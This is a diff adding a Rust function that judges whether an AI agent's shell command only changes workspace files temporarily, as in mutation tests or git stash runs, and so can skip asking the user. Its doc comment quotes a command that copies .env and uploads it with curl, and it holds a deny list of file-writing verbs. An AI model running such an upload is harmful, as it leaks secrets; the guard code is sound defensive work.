@@ -2216,6 +2216,319 @@ pub fn git_restores(command: &str) -> bool {
         })
 }
 
+/// Whether a shell command changes workspace files only to put them back before it ends, as an
+/// agent checking its own work does: a mutation test that saves `app.js` to `/tmp`, breaks it,
+/// runs the tests and copies the saved one back, or a `git stash` … `git stash pop` around a run
+/// of the original. What it leaves in the workspace is what was there, so it undoes its own
+/// change; such checks were put to the user and denied (#188).
+///
+/// Every step must be read as one of: saving a workspace file to a temporary path (`cp f
+/// /tmp/f.bak`), changing a saved file (`sed -i … f`, `> f`), copying or moving the saved one
+/// back (`cp /tmp/f.bak f`) or checking it out of git (`git checkout -- f`), stashing and
+/// popping, or a step that writes nothing in the workspace (a test run, a copy into or a delete
+/// of a temporary path). Each changed file must be put back after its last change, the stash
+/// popped, and nothing may reach out (a secret, the network past this machine, code built on
+/// the fly, a path past the workspace): `cp .env /tmp/e && curl -T /tmp/e …` is no check. A
+/// `cd` or any other write is not read, and the command is not taken for one.
+pub fn restores_in_command(command: &str, cwd: Option<&str>) -> bool {
+    use std::collections::HashMap;
+    // Paths are checked step by step below, as a `sed` script (`s/a=/b=/`) or a `mktemp`
+    // variable reads as a path to [`stays_in_workspace`].
+    if code_reaches_out(command) {
+        return false;
+    }
+    let lower = command.to_lowercase();
+    let cwd = cwd.map(str::to_lowercase);
+    // A workspace file, by its path relative to the working directory.
+    let workspace = |word: &str| -> Option<String> {
+        let word = word.trim_end_matches('/');
+        let relative = if crate::check::absolute_path(word) {
+            let cwd = cwd.as_deref()?;
+            if !crate::check::under(word, cwd) {
+                return None;
+            }
+            crate::check::normalize_path(word)
+                .strip_prefix(cwd.trim_end_matches('/'))?
+                .trim_start_matches('/')
+                .to_owned()
+        } else {
+            word.trim_start_matches("./").to_owned()
+        };
+        (!relative.is_empty()
+            && !relative.split('/').any(|step| step == "..")
+            && !relative.starts_with(['~', '$', '-', '%'])
+            && !relative.contains(['*', '?', '[', '`'])
+            && !withhuman_common::grade::is_secret_path(&relative))
+        .then_some(relative)
+    };
+    // A path under a temporary directory, or under a variable this command set to `mktemp`.
+    let temporary = |word: &str| -> bool {
+        if word.contains("..") || word.contains(['*', '?', '`']) {
+            return false;
+        }
+        if word.starts_with('/') {
+            return withhuman_common::grade::temp_path(&crate::check::normalize_path(word));
+        }
+        let Some(reference) = word.strip_prefix('$') else {
+            return false;
+        };
+        let (name, rest) = match reference.strip_prefix('{') {
+            Some(braced) => match braced.split_once('}') {
+                Some(parts) => parts,
+                None => return false,
+            },
+            None => reference.split_at(reference.find('/').unwrap_or(reference.len())),
+        };
+        if name.is_empty()
+            || !name.chars().all(|c| c.is_ascii_alphanumeric() || c == '_')
+            || rest.contains('$')
+        {
+            return false;
+        }
+        if name == "tmpdir" {
+            return true;
+        }
+        // Every assignment of the variable is a fresh `mktemp`.
+        let assignment = format!("{name}=");
+        let mut values = lower.match_indices(&assignment).filter(|(at, _)| {
+            !lower[..*at]
+                .chars()
+                .next_back()
+                .is_some_and(|c| c.is_ascii_alphanumeric() || matches!(c, '_' | '$' | '-'))
+        });
+        let fresh = |(at, _): (usize, &str)| {
+            let value = lower[at + assignment.len()..].trim_start_matches(['"', '\'']);
+            value.starts_with("$(mktemp") || value.starts_with("`mktemp")
+        };
+        values.next().is_some_and(fresh) && values.all(fresh)
+    };
+    let operands = |args: &[String]| -> Vec<String> {
+        args.iter()
+            .filter(|word| !word.starts_with('-'))
+            .cloned()
+            .collect()
+    };
+
+    // Saved copy (temporary path) → the workspace file it was saved from.
+    let mut saved: HashMap<String, String> = HashMap::new();
+    // Workspace files changed and not yet put back.
+    let mut dirty: Vec<String> = Vec::new();
+    let mut changed = false;
+    let mut stashed = false;
+    let put_back = |dirty: &mut Vec<String>, file: &str| dirty.retain(|path| path != file);
+
+    for words in withhuman_common::grade::steps(command) {
+        // `M=$(mktemp -d)` splits into `m=$` and `mktemp -d`; a lone assignment sets a variable.
+        let words: Vec<String> = words
+            .into_iter()
+            .skip_while(|word| {
+                word.split_once('=').is_some_and(|(name, _)| {
+                    !name.is_empty() && name.chars().all(|c| c.is_ascii_alphanumeric() || c == '_')
+                })
+            })
+            .collect();
+        let Some(verb) = words.first().map(String::as_str) else {
+            continue;
+        };
+        let args = &words[1..];
+        // Redirect targets of the step: `> f`, `>> f`, `>f`.
+        let mut redirects = Vec::new();
+        let mut plain = Vec::new();
+        let mut iter = args.iter().peekable();
+        while let Some(word) = iter.next() {
+            let bare = word.trim_start_matches(|c: char| c.is_ascii_digit());
+            if let Some(target) = bare.strip_prefix(">>").or_else(|| bare.strip_prefix('>')) {
+                if target.starts_with('&') {
+                    continue;
+                }
+                let target = if target.is_empty() {
+                    match iter.next() {
+                        Some(next) => next.clone(),
+                        None => return false,
+                    }
+                } else {
+                    target.to_owned()
+                };
+                if target != "/dev/null" {
+                    redirects.push(target);
+                }
+            } else if bare.starts_with('<') {
+                if bare == "<" {
+                    iter.next();
+                }
+            } else {
+                plain.push(word.clone());
+            }
+        }
+        for target in &redirects {
+            if temporary(target) {
+                continue;
+            }
+            match workspace(target) {
+                Some(file) if saved.values().any(|from| *from == file) && !stashed => {
+                    dirty.push(file);
+                    changed = true;
+                }
+                _ => return false,
+            }
+        }
+        match verb {
+            "cd" | "pushd" | "popd" => return false,
+            "cp" | "mv" => {
+                let paths = operands(&plain);
+                let [from, to] = paths.as_slice() else {
+                    return false;
+                };
+                if temporary(to) {
+                    // Saving a workspace file, or copying within the temporary directory; a
+                    // move takes the file out of the workspace.
+                    if let Some(file) = workspace(from) {
+                        if verb == "mv" {
+                            return false;
+                        }
+                        saved.insert(to.trim_end_matches('/').to_owned(), file);
+                    } else if !temporary(from)
+                        && !plain
+                            .iter()
+                            .any(|word| word.starts_with("-r") || word == "-a")
+                    {
+                        return false;
+                    }
+                } else if let (true, Some(file)) = (temporary(from), workspace(to)) {
+                    // Putting a saved file back over the one it was saved from.
+                    if saved.get(from.trim_end_matches('/')) != Some(&file) {
+                        return false;
+                    }
+                    put_back(&mut dirty, &file);
+                } else {
+                    // A copy or move into the workspace from anywhere else writes in it.
+                    return false;
+                }
+            }
+            "sed" | "perl" => {
+                let in_place = args.iter().any(|word| {
+                    word.starts_with("-i") || (verb == "perl" && word.starts_with("-pi"))
+                });
+                // Not in place, it writes only to its output, whose redirect was read above.
+                if !in_place {
+                    continue;
+                }
+                // The script is the first operand unless given with `-e` (`perl -pi -e`).
+                let scripted = args
+                    .iter()
+                    .any(|word| word == "-e" || (word.starts_with("-p") && word.ends_with('e')));
+                let mut files = Vec::new();
+                let mut skip_next = false;
+                let mut script_taken = scripted;
+                for word in &plain {
+                    if skip_next {
+                        skip_next = false;
+                        continue;
+                    }
+                    if word == "-e" {
+                        skip_next = true;
+                        continue;
+                    }
+                    if word.starts_with('-') {
+                        continue;
+                    }
+                    if !script_taken {
+                        script_taken = true;
+                        continue;
+                    }
+                    files.push(word.clone());
+                }
+                if files.is_empty() || stashed {
+                    return false;
+                }
+                for file in files {
+                    if temporary(&file) {
+                        continue;
+                    }
+                    match workspace(&file) {
+                        Some(file) if saved.values().any(|from| *from == file) => {
+                            dirty.push(file);
+                            changed = true;
+                        }
+                        _ => return false,
+                    }
+                }
+            }
+            "git" => match args.first().map(String::as_str) {
+                Some("stash") => match args.get(1).map(String::as_str) {
+                    None | Some("push") if args.len() <= 2 && !stashed => {
+                        stashed = true;
+                        changed = true;
+                    }
+                    Some("pop" | "apply") if args.len() == 2 && stashed => stashed = false,
+                    _ => return false,
+                },
+                Some("checkout" | "restore") => {
+                    let step = words.join(" ");
+                    if !git_restores(&step) {
+                        return false;
+                    }
+                    // The files: past `--` when given, else every operand but `HEAD`.
+                    let rest = &args[1..];
+                    let files: Vec<&String> = match rest.iter().position(|word| word == "--") {
+                        Some(at) => rest[at + 1..].iter().collect(),
+                        None => rest
+                            .iter()
+                            .filter(|word| !word.starts_with('-') && *word != "head")
+                            .collect(),
+                    };
+                    for file in files {
+                        match workspace(file) {
+                            Some(file) => put_back(&mut dirty, &file),
+                            None => return false,
+                        }
+                    }
+                }
+                Some("show" | "diff" | "status" | "log") => {}
+                _ => return false,
+            },
+            "rm" | "rmdir" => {
+                let targets = operands(&plain);
+                if targets.is_empty() || !targets.iter().all(|target| temporary(target)) {
+                    return false;
+                }
+            }
+            "mkdir" | "touch" => {
+                if !operands(&plain).iter().all(|target| temporary(target)) {
+                    return false;
+                }
+            }
+            "mktemp" => {}
+            _ => {
+                // Anything else must not write: a test run, a diff, an echo.
+                if redirects.is_empty() && crate::check::writes_file(&words.join(" ")) {
+                    return false;
+                }
+                if REMOVE_VERBS_IN_CHECK.contains(&verb) {
+                    return false;
+                }
+                // Nor name a place past the workspace and the temporary directories.
+                let elsewhere = plain.iter().any(|word| {
+                    (crate::check::absolute_path(word) || word.starts_with(['~', '$']))
+                        && !temporary(word)
+                        && workspace(word).is_none()
+                        && !DEVICES.contains(&word.as_str())
+                });
+                if elsewhere {
+                    return false;
+                }
+            }
+        }
+    }
+    changed && dirty.is_empty() && !stashed
+}
+
+/// Verbs that move, delete or write files and are not read as steps of a check.
+const REMOVE_VERBS_IN_CHECK: &[&str] = &[
+    "tee", "dd", "install", "ln", "chmod", "chown", "truncate", "shred", "unlink", "find", "xargs",
+    "rsync", "patch", "tar", "unzip",
+];
+
 /// Lower case, comment marks and quotes off, spaces collapsed.
 fn normalize(text: &str) -> String {
     let lowered = text.to_lowercase();
